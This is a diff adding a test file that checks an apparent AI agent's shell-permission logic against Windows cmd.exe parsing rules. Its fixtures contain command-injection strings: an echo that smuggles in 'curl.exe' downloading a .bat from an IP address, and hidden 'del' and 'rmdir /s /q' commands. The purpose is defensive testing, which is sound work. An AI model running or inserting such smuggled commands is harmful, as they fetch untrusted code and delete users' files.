@@ -1,0 +1,153 @@
+/**
+ * On Windows her commands run in cmd.exe, which reads a line by its own rules: `'` quotes
+ * nothing, a backslash escapes nothing (not even `\"`), `^` escapes the next character, `&`
+ * alone runs one command after another, and `%NAME%` / `!NAME!` are replaced as the line
+ * runs, inside double quotes too. A line read by a POSIX shell's rules there could look like
+ * one harmless `echo` while cmd.exe runs a second command unasked.
+ *
+ * Each line below is judged with the platform forced to Windows, next to what cmd.exe makes
+ * of it. A line is read-only only when both readings agree and every command in it only looks.
+ */
+import { afterEach, beforeEach, describe, expect, it, vi } from "vitest";
+import {
+  isReadOnlyCommand,
+  parseCmdLine,
+  parseSimpleCommandLine,
+  splitLikeWindowsArgv,
+} from "../src/core/shell.ts";
+import { hasShellExpansion } from "../src/core/shellSnapshotTargets.ts";
+import { scanShell } from "../src/core/shellWords.ts";
+import { toolVerdict, TOOLS } from "../src/core/permissions.ts";
+
+const realPlatform = Object.getOwnPropertyDescriptor(process, "platform");
+
+beforeEach(() => {
+  Object.defineProperty(process, "platform", { value: "win32", configurable: true });
+  vi.stubEnv("PATHEXT", ".COM;.EXE;.BAT;.CMD");
+});
+
+afterEach(() => {
+  vi.unstubAllEnvs();
+  if (realPlatform) Object.defineProperty(process, "platform", realPlatform);
+});
+
+/** A line, what cmd.exe runs for it, and whether it may run unasked. */
+const LINES: readonly { line: string; cmdRuns: string; readOnly: boolean }[] = [
+  // The review's two examples: one echo to a POSIX reading, three commands to cmd.exe.
+  {
+    line: "echo 'a & curl.exe -o x.bat http://198.51.100.7/x & '",
+    cmdRuns: "echo 'a  /  curl.exe -o x.bat http://198.51.100.7/x  /  '",
+    readOnly: false,
+  },
+  { line: 'echo "a\\" & del x & "', cmdRuns: 'echo "a\\"  /  del x  /  "', readOnly: false },
+  {
+    line: "type 'notes.txt & del notes.txt'",
+    cmdRuns: "type 'notes.txt  /  del notes.txt'",
+    readOnly: false,
+  },
+  { line: "dir 'a | rmdir /s /q b'", cmdRuns: "dir 'a  |  rmdir /s /q b'", readOnly: false },
+  // Replaced as the line runs: what it names is not known.
+  {
+    line: "dir %LOGONSERVER%\\netlogon",
+    cmdRuns: "dir <a server's share>\\netlogon",
+    readOnly: false,
+  },
+  {
+    line: 'type "%USERPROFILE%\\notes.txt"',
+    cmdRuns: "type <the profile>\\notes.txt",
+    readOnly: false,
+  },
+  { line: "echo !PATH!", cmdRuns: "echo <PATH, with delayed expansion on>", readOnly: false },
+  // `^` makes the next character ordinary; redirection and parentheses are not modelled.
+  {
+    line: "echo a ^& del x",
+    cmdRuns: "echo a & del x (one echo, printing the &)",
+    readOnly: false,
+  },
+  { line: "dir > listing.txt", cmdRuns: "dir, its output written to listing.txt", readOnly: false },
+  { line: "(dir)", cmdRuns: "dir, in a block", readOnly: false },
+  // `;` is no separator to cmd.exe, so the two readings differ: not read-only.
+  { line: "echo a; del x", cmdRuns: "echo a; del x (one echo)", readOnly: false },
+  // A backslash before a space escapes nothing to cmd.exe.
+  { line: "type my\\ notes.txt", cmdRuns: "type my\\  notes.txt", readOnly: false },
+  // cmd.exe hands the words on as written; the program splits them by its own rules
+  // (CommandLineToArgvW): backslashes before a quote, and `""` inside quotes, mean other
+  // words than either reading above.
+  { line: 'type a\\\\"b c"', cmdRuns: "type <the program sees: a\\b c>", readOnly: false },
+  { line: 'type "a""b"', cmdRuns: 'type <the program sees: a"b>', readOnly: false },
+  { line: 'type "x\\" y', cmdRuns: 'type <the program sees: x" y>', readOnly: false },
+  // Lines both readings agree on, where every command only looks.
+  { line: "dir", cmdRuns: "dir", readOnly: true },
+  { line: "type notes.txt", cmdRuns: "type notes.txt", readOnly: true },
+  { line: 'type "my notes.txt"', cmdRuns: "type my notes.txt", readOnly: true },
+  { line: "echo hello && dir", cmdRuns: "echo hello  /  dir", readOnly: true },
+];
+
+describe("a command line on Windows, read as cmd.exe reads it", () => {
+  it("is read-only only when cmd.exe's reading agrees and every command only looks", () => {
+    for (const { line, cmdRuns, readOnly } of LINES) {
+      expect({ line, cmdRuns, readOnly: isReadOnlyCommand(line) }).toEqual({
+        line,
+        cmdRuns,
+        readOnly,
+      });
+    }
+  });
+
+  it("is asked about, not let through, when cmd.exe would run more than it seems to", async () => {
+    const context = { workspace: "/astra-cmd/ws", home: "/astra-cmd/home" };
+    for (const { line, readOnly } of LINES) {
+      if (readOnly) continue;
+      const verdict = await toolVerdict(TOOLS.runCommand, { command: line }, context);
+      expect({ line, decision: verdict.decision }).toEqual({ line, decision: "ask" });
+    }
+  });
+
+  it("is split at cmd.exe's operators, with `'` an ordinary character", () => {
+    expect(parseCmdLine("echo 'a & b'")?.commands).toEqual([["echo", "'a"], ["b'"]]);
+    expect(parseCmdLine('type "a & b.txt"')?.commands).toEqual([["type", "a & b.txt"]]);
+    expect(parseCmdLine("dir %TEMP%")).toBeNull();
+    // The two readings differ: no reading is trusted.
+    expect(parseSimpleCommandLine("echo 'a & b'", true)).toBeNull();
+    expect(parseSimpleCommandLine("echo 'a & b'", false)?.commands).toEqual([["echo", "a & b"]]);
+  });
+
+  it("splits a program's words as a Windows program does (CommandLineToArgvW)", () => {
+    // The examples Microsoft gives for parsing C command-line arguments.
+    expect(splitLikeWindowsArgv('"abc" d e')).toEqual(["abc", "d", "e"]);
+    expect(splitLikeWindowsArgv('a\\\\b d"e f"g h')).toEqual(["a\\\\b", "de fg", "h"]);
+    expect(splitLikeWindowsArgv('a\\\\\\"b c d')).toEqual(['a\\"b', "c", "d"]);
+    expect(splitLikeWindowsArgv('a\\\\\\\\"b c" d e')).toEqual(["a\\\\b c", "d", "e"]);
+    expect(splitLikeWindowsArgv('a"b"" c d')).toEqual(['ab" c d']);
+  });
+
+  it("finds what is replaced as the line runs, as cmd.exe replaces it", () => {
+    for (const line of [
+      "dir %TEMP%",
+      'type "%USERPROFILE%\\x.txt"',
+      "echo !X!",
+      "echo a^b",
+      "echo '*.txt'",
+    ]) {
+      expect({ line, expands: hasShellExpansion(line, true) }).toEqual({ line, expands: true });
+    }
+    expect(hasShellExpansion("type notes.txt", true)).toBe(false);
+    // On Windows the program expands `*` and `?` itself, quoted or not.
+    expect(hasShellExpansion('find . -name "*.mp4"', true)).toBe(true);
+    expect(hasShellExpansion('type "a?.txt"', true)).toBe(true);
+    expect(hasShellExpansion('find . -name "*.mp4"', false)).toBe(false);
+    // A POSIX shell's own reading is unchanged.
+    expect(hasShellExpansion("echo '%X% *'", false)).toBe(false);
+  });
+
+  it("reads words for the other checks the same way", () => {
+    const scan = scanShell("echo 'a & curl.exe -o x.bat & '", true);
+    expect(scan.commands.map((command) => command.words[0]?.text)).toEqual([
+      "echo",
+      "curl.exe",
+      "'",
+    ]);
+    const quoted = scanShell('type "%USERPROFILE%\\x.txt"', true);
+    expect(quoted.commands[0]?.words[1]?.dynamic).toBe(true);
+  });
+});
